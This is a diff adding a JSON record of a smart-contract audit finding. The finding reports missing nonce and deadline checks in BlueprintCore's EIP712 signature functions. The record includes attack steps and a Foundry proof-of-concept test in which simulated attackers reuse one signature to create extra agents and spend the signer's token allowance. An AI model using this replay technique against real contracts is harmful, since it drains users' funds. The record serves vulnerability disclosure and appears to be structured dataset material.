@@ -1,0 +1,48 @@
+{
+ "report_id": "394",
+ "claimed_severity": "High",
+ "title": "Lack of nonce and deadline in multiple function that uses EIP712 may cause replay attack.",
+ "target_contracts": [
+  "BlueprintCore"
+ ],
+ "target_functions": [
+  "createProjectIDAndProposalRequestWithSig",
+  "createProjectIDAndDeploymentRequestWithSig",
+  "createAgentWithTokenWithSig",
+  "createAgentWithWhitelistUsersWithSig",
+  "createAgentWithSigWithNFT",
+  "updateWorkerDeploymentConfigWithSig"
+ ],
+ "preconditions": [
+  "User has signed a valid EIP712 message for one of the WithSig functions",
+  "Signature does not include a nonce or deadline",
+  "Payment token address is set and signer has approved the BlueprintCore contract to spend tokens"
+ ],
+ "attacker_capabilities": [
+  "Any address (EOA or contract) that obtains or captures a valid offchain signature",
+  "Can call the WithSig functions on-chain"
+ ],
+ "attack_steps": [
+  "Attacker captures a valid EIP712 signature produced by a user for a function such as createAgentWithTokenWithSig",
+  "Attacker calls createAgentWithTokenWithSig with the same signature but a different projectId, since the signature is not bound to a nonce or deadline",
+  "Another attacker repeats the call with yet another projectId using the same signature",
+  "Each replayed call succeeds, creating additional agents and consuming the signer's token allowance"
+ ],
+ "claimed_impact": "An attacker can replay captured signatures to create unlimited agents, exhausting the signer's token allowances and disrupting protocol operations, potentially causing loss of funds.",
+ "impact_type": "sig_replay",
+ "has_coded_poc": true,
+ "coded_poc": "function test_createAgentReplayAttack3() public {\n        string memory base64Proposal = \"test base64 proposal\";\n        string memory serverURL = \"http://example.com\";\n    \n        // Generate the signature\n        (bytes memory signature, address signerAddress) = generateSignature(projectId, base64Proposal, serverURL);\n    \n        // Add the payment address and set costs\n        blueprint.addPaymentAddress(address(mockToken));\n        blueprint.setCreateAgentTokenCost(address(mockToken), 0);\n        //blueprint.setFeeCollectionWalletAddress(address(this));\n    \n        // Give tokens to the signer\n        deal(address(mockToken), signerAddress, 1000);\n        vm.prank(signerAddress);\n        mockToken.approve(address(blueprint), type(uint256).max);\n    \n        // First transaction (legitimate)\n        vm.prank(makeAddr(\"bigtomony\"));\n        bytes32 requestID1 = blueprint.createAgentWithTokenWithSig(\n            projectId, base64Proposal, workerAddress, serverURL, address(mockToken), signature\n        );\n        \n        // Here's where the replay attack happens - attacker creates a totally different project\n        bytes32 differentProjectId = bytes32(uint256(projectId) + 1);\n        \n        vm.prank(makeAddr(\"attacker\"));\n        bytes32 requestID2 = blueprint.createAgentWithTokenWithSig(\n            differentProjectId, base64Proposal, workerAddress, serverURL, address(mockToken), signature\n        );\n        \n        //the second call succeeded using the same signature\n        bytes32 thirdProjectId = bytes32(uint256(projectId) + 2);\n        \n        vm.prank(makeAddr(\"anotherAttacker\"));\n        blueprint.createAgentWithTokenWithSig(\n            thirdProjectId, base64Proposal, workerAddress, serverURL, address(mockToken), signature\n        );\n    }",
+ "report_functions": [
+  "addPaymentAddress",
+  "createAgentWithSigWithNFT",
+  "createAgentWithTokenWithSig",
+  "createAgentWithWhitelistUsersWithSig",
+  "createProjectIDAndDeploymentRequestWithSig",
+  "createProjectIDAndProposalRequestWithSig",
+  "getRequestDeploymentDigest",
+  "getSignerAddress",
+  "setCreateAgentTokenCost",
+  "setFeeCollectionWalletAddress",
+  "updateWorkerDeploymentConfigWithSig"
+ ]
+}
